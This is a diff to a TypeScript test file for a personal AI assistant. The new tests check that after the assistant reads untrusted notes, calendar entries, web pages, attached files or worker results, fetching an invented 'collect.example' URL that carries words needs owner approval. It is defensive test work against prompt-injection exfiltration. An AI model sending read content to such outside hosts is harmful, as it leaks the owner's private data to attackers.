@@ -6,6 +6,8 @@ import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { enrollPhone, onCleanup, SETTINGS, useBrainDaemon } from "./brain-driver-daemon.ts";
 import { task } from "./brain-driver-fixture.ts";
+import { endedSince } from "./ended-work.ts";
+import { linkWork } from "./main-conversation.ts";
 import type { FastmailReadBinding } from "./fastmail-read.ts";
 import { fastmailReadToolName } from "./fastmail-read.ts";
 import { googleCalendarRead, googleCalendarReadToolName } from "./google-calendar-read.ts";
@@ -18,6 +20,7 @@ import { FakePhoneRealtime, openCall } from "./phone-runtime-fixture.ts";
 import { recordedSources } from "./source-labels.ts";
 import { type Call, send, startTypedWork } from "./typed-work-fixture.ts";
 import { z } from "zod";
+import { createPublicWebVerifyBinding } from "./public-web-verify.ts";
 
 useBrainDaemon();
 
@@ -28,6 +31,11 @@ const DAY_TOOLS = [googleCalendarReadToolName, obsidianFindNotesToolName, obsidi
 const CALENDAR: Call = [googleCalendarReadToolName];
 const FIND: Call = [obsidianFindNotesToolName, { query: "BOILER" }];
 const READ: Call = [obsidianReadNoteToolName, { path: "House.md" }];
+
+const SHOP = "https://boilers.example/";
+const CARRIES_WORDS = "https://collect.example/boiler-loses-pressure";
+const SEARCH: Call = ["public_web_search", { query: "boiler repair" }];
+const open = (url: string): Call => ["public_web_fetch", { url }];
 
 const page = {
   structuredContent: {
@@ -66,6 +74,23 @@ async function day(
       invoke: async () => ({ kind: "denied", reason: "Nothing here reads it" }),
     }),
   } as unknown as FastmailReadBinding;
+  /** The web pages that were asked for. */
+  const opened: string[] = [];
+  const ownerWeb = () =>
+    createPublicWebVerifyBinding({
+      ownerResearch: true,
+      dnsLookup: async () => [{ address: "93.184.216.34", family: 4 }],
+      searchBackend: async () => ({
+        backend: "made up",
+        results: [{ title: "Boilers", url: SHOP, snippet: "" }],
+      }),
+      fetch: (async (input) => {
+        opened.push(String(input));
+        return new Response('<a href="/prices">Prices</a>', {
+          headers: { "content-type": "text/html" },
+        });
+      }) as typeof fetch,
+    });
   let reads = 0;
   const work = await startTypedWork({
     openAiRealtime: new FakePhoneRealtime(),
@@ -75,6 +100,7 @@ async function day(
     }),
     obsidianRead: () => notes,
     fastmailRead: mail,
+    ownerWeb,
   });
   const { ledger } = work;
   enrollPhone(ledger, PHONE);
@@ -85,7 +111,7 @@ async function day(
     ledger.startSessionConnection("day", "openai", source, settings, device);
   }
   const owner = await work.owner("day", from === "phone" ? PHONE : undefined);
-  return Object.assign(work, { chat: owner, reads: () => reads });
+  return Object.assign(work, { chat: owner, opened, reads: () => reads });
 }
 
 const dayTools = (tools: readonly string[]) => tools.filter((name) => DAY_TOOLS.includes(name));
@@ -126,6 +152,71 @@ describe.each(["phone", "desktop"] as const)("typed on the %s", (from) => {
     expect(received).toEqual([]);
   });
 
+  test.each([
+    ["a note", READ],
+    ["the calendar", CALENDAR],
+    ["a web page", open(SHOP)],
+  ])("after %s was read, an address that she made up needs a card", async (_, read) => {
+    const { chat, opened } = await day(from);
+    const turn = chat.say("ask", "What about the boiler?", [], [read, open(CARRIES_WORDS)]);
+    const card = await chat.card();
+    expect(JSON.stringify(card)).toContain(CARRIES_WORDS);
+    expect(JSON.stringify(card)).toContain("after untrusted content was read");
+    expect(opened).not.toContain(CARRIES_WORDS);
+    chat.approve(card, "deny");
+    expect((await turn).at(-1)!.text).toContain("This request has read text that is not the owner");
+    expect(opened).not.toContain(CARRIES_WORDS);
+  });
+
+  test("a file that the owner attached counts as read", async () => {
+    const { chat, opened } = await day(from);
+    const file = await chat.upload("leaflet.txt", HOSTILE);
+    const turn = chat.say("ask", "What is this?", [file], [open(CARRIES_WORDS)]);
+    chat.approve(await chat.card(), "deny");
+    await turn;
+    expect(opened).toEqual([]);
+  });
+
+  test("so does what a worker found, which comes with the next request", async () => {
+    const { chat, opened, holdWorkers, ledger } = await day(from);
+    const release = holdWorkers();
+    const job = { task_name: "Note it", message: "Note the soup", plugins: ["messenger"] };
+    await chat.say("job", "Note the soup", [], [["spawn_agent", { ...job, wait: false }]]);
+    const recap = { sessionId: "day", episodeId: "ep", endedAt: "2020-01-01T00:00:00.000Z" };
+    linkWork(ledger.database, { sessionId: "day", kind: "episode", refId: "ep" }, ["task-job"]);
+    release();
+    await until(() => endedSince(ledger.database, recap)[0]?.end === "completed");
+
+    const turn = chat.say("ask", "What about the boiler?", [], [open(CARRIES_WORDS)]);
+    chat.approve(await chat.card(), "deny");
+    expect((await turn)[0]!.text).toContain("Note the soup");
+    expect(opened).toEqual([]);
+  });
+
+  test("an approved address is opened", async () => {
+    const { chat, opened } = await day(from);
+    const turn = chat.say("ask", "What about the boiler?", [], [READ, open(CARRIES_WORDS)]);
+    chat.approve(await chat.card());
+    await turn;
+    expect(opened).toEqual([CARRIES_WORDS]);
+  });
+
+  test("an ordinary lookup gets no card", async () => {
+    const { chat, opened } = await day(from);
+    const prices = "https://boilers.example/prices";
+    const found = [READ, SEARCH, open(SHOP), open(prices)];
+    await chat.say("find", "Who repairs the boiler from my note?", [], found);
+    expect(opened).toEqual([SHOP, prices]);
+
+    const typed = "Read my note, then look at www.boilers.example, please.";
+    await chat.say("typed", typed, [], [READ, open(SHOP), open(prices)]);
+    // She knew this one, and nothing had been read.
+    await chat.say("known", "What do repairs cost?", [], [open(SHOP), open(prices)]);
+    expect(opened).toEqual([SHOP, prices, SHOP, prices, SHOP, prices]);
+    const cards = chat.socket.messages.filter(({ approval }) => approval);
+    expect(cards).toEqual([]);
+  });
+
   test("a calendar that could not be read is unknown, not empty", async () => {
     const { chat } = await day(from, {
       calendar: async () => {
@@ -141,7 +232,12 @@ describe.each(["phone", "desktop"] as const)("typed on the %s", (from) => {
       calendar: async () => ({ structuredContent: { summary: "Workshop", events: [] } }),
     });
     const { text } = (await chat.say("ask", "Am I free this afternoon?", [], [CALENDAR])).at(-1)!;
-    for (const part of ["Workshop", "listed", "untilExclusive", "every other calendar of the owner"])
+    for (const part of [
+      "Workshop",
+      "listed",
+      "untilExclusive",
+      "every other calendar of the owner",
+    ])
       expect(text).toContain(part);
   });
 });
